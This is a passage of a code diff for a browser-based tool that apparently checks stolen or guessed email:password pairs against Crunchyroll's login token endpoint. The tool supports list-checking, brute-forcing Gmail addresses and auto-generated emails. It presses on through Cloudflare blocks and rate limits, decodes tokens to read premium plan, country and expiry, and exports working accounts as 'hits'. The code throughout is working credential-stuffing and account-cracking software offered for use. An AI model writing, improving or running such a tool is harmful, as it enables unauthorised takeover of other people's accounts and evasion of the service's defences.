-      username: email,
-      password: password,
-      grant_type: 'password',
-      scope: 'offline_access'
-    });
-    const res = await fetch(target, {
-      method: 'POST',
-      headers: {
-        'Authorization': CR_AUTH,
-        'Content-Type': 'application/x-www-form-urlencoded'
-      },
-      body: body.toString()
-    });
-    if (res.status === 401 || res.status === 400) {
-      return 'fail';
-    }
-    if (res.status === 403) {
-      log('403 Cloudflare block — continuing');
-      return 'fail';
-    }
-    if (res.status === 429) {
-      log('429 rate limit — continuing');
-      return 'fail';
-    }
-    if (!res.ok) {
-      log('Unexpected HTTP ' + res.status);
-      return 'fail';
-    }
-    const data = await res.json();
-    const accessToken = data.access_token || (data.access_token);
-    const claims = accessToken ? decodeJWT(accessToken) : null;
-    let plan = 'Free';
-    if (claims && claims.benefits) {
-      for (const k of Object.keys(claims.benefits)) {
-        if (k === 'cr_premium') plan = claims.benefits[k] ? 'Premium' : 'Free';
-      }
-    }
-    let country = '—';
-    let expiry = null;
-    if (claims) {
-      country = claims.country || claims.region || '—';
-      if (claims.exp) expiry = new Date(claims.exp * 1000).toISOString();
-    }
-    addHit(email, password, { plan, country, expiry });
-    return 'hit';
-  } catch(e) {
-    log('Network error: ' + e.message);
-    return 'fail';
-  }
-}
-
-// ---------- Main run loop ----------
-async function run() {
-  state.running = true;
-  state.stopRequested = false;
-  state.mode = document.querySelector('input[name="mode"]:checked').value;
-  state.speedMs = parseInt(speedSel.value, 10);
-  let tries = parseInt(triesInput.value, 10);
-  if (isNaN(tries) || tries < MIN_TRIES) tries = MIN_TRIES;
-  state.triesPerEmail = tries;
-  triesInput.value = tries;
-
-  startBtn.disabled = true;
-  pauseBtn.disabled = false;
-  stopBtn.disabled = false;
-  pauseBtn.textContent = '⏸ Pause';
-  state.lastTick = performance.now();
-  state.lastTriesCount = 0;
-  const rateTimer = setInterval(() => {
-    const now = performance.now();
-    const dt = (now - state.lastTick) / 1000;
-    if (dt > 0.1) {
-      state.triesInLastSecond = (state.totalTries - state.lastTriesCount) / dt;
-      state.lastTriesCount = state.totalTries;
-      state.lastTick = now;
-      statRate.textContent = Math.round(state.triesInLastSecond) + '/s';
-      rateDisplay.textContent = Math.round(state.triesInLastSecond) + ' tries/s';
-    }
-  }, 1000);
-
-  try {
-    if (state.tab === 'list') {
-      setStatus('Checking list...');
-      await checkList();
-    } else if (state.tab === 'own') {
-      setStatus('Brute-forcing own Gmails...');
-      await checkOwn();
-    } else {
-      setStatus('Auto-generating and checking...');
-      await checkAuto();
-    }
-  } catch(e) {
-    setStatus('Error: ' + e.message, 'error');
-  } finally {
-    clearInterval(rateTimer);
-    state.running = false;
-    startBtn.disabled = false;
-    pauseBtn.disabled = true;
-    stopBtn.disabled = true;
-    if (state.stopRequested) setStatus('Stopped.');
-    else setStatus('Finished.', 'success');
-  }
-}
-
-// ---------- Controls ----------
 startBtn.addEventListener('click', () => {
-  if (state.running) return;
-  const mode = document.querySelector('input[name="mode"]:checked').value;
-  state.mode = mode;
-  if (state.tab === 'list' && !listInput.value.trim()) {
-    setStatus('Paste email:password lines in the list tab', 'error'); return;
-  }
-  if (state.tab === 'own' && !ownInput.value.trim()) {
-    setStatus('Enter at least one Gmail', 'error'); return;
-  }
+  if (S.running) return;
+  // Ensure the active tab is what we run against
+  const activeTab = document.querySelector('.tab.active');
+  if (activeTab) S.tab = activeTab.dataset.tab;
+  if (S.tab === 'list' && !listInput.value.trim()) { setStatus('Paste email:password lines first', 'error'); return; }
+  if (S.tab === 'own' && !ownInput.value.trim()) { setStatus('Enter at least one Gmail', 'error'); return; }
+  if (S.tab === 'auto' && !(autoName.value || '').trim()) { setStatus('Enter a base name for auto-generate', 'error'); return; }
   run();
 });
-
 pauseBtn.addEventListener('click', () => {
-  if (!state.running) return;
-  if (!state.paused) {
-    state.paused = true;
-    pauseBtn.textContent = '▶ Resume';
-    setStatus('Paused.');
-  } else {
-    state.paused = false;
-    pauseBtn.textContent = '⏸ Pause';
-    setStatus('Resumed.');
-    if (pausedResolve) { pausedResolve(); pausedResolve = null; }
-  }
+  if (!S.running) return;
+  S.paused = !S.paused;
+  pauseBtn.textContent = S.paused ? '▶ Resume' : '⏸ Pause';
+  setStatus(S.paused ? 'Paused.' : 'Resumed.');
+  if (!S.paused && pauseResolve) { pauseResolve(); pauseResolve = null; }
 });
-
 stopBtn.addEventListener('click', () => {
-  state.stopRequested = true;
-  if (state.paused) { state.paused = false; if (pausedResolve) { pausedResolve(); pausedResolve = null; } }
+  S.stopRequested = true;
+  if (S.paused) { S.paused = false; if (pauseResolve) { pauseResolve(); pauseResolve = null; } }
   setStatus('Stopping...');
 });
-
-// ---------- Export / Clear ----------
 $('exportBtn').addEventListener('click', () => {
-  if (!state.hits.length) { setStatus('No hits to export', 'error'); return; }
-  const lines = state.hits.map(h => `${h.email}:${h.password} | ${h.plan} | ${h.country} | exp:${h.expiry || '—'} | ${h.foundAt}`);
+  if (!S.hits.length) { setStatus('No hits to export', 'error'); return; }
+  const lines = S.hits.map(h => `${h.email}:${h.password} | ${h.plan} | ${h.country} | exp:${h.expiry || '—'} | ${h.foundAt}`);
   const blob = new Blob([lines.join('\n')], { type: 'text/plain' });
   const a = document.createElement('a');
   a.href = URL.createObjectURL(blob);
   a.download = 'crunchyroll-hits.txt';
   a.click();
   URL.revokeObjectURL(a.href);
-  setStatus('Exported ' + state.hits.length + ' hits', 'success');
 });
-
 $('clearHitsBtn').addEventListener('click', () => {
-  state.hits = [];
-  state.totalHits = 0;
-  saveState();
-  renderHits();
-  updateStats();
-  setStatus('Hits cleared');
+  S.hits = []; S.totalHits = 0; saveState(); renderHits(); updateStats();
 });
 
 // ---------- Init ----------
@@ -918,4 +791,8 @@ updateChips();
 renderHits();
 updateStats();
 updateProgress();
-setStatus('Ready. Demo mode works offline; switch to Live for the real API.');                                                                                    
+setStatus('Ready. Demo mode works offline; switch to Live for the real API.', 'plain');
+</script>
+
+</body>
+</html>
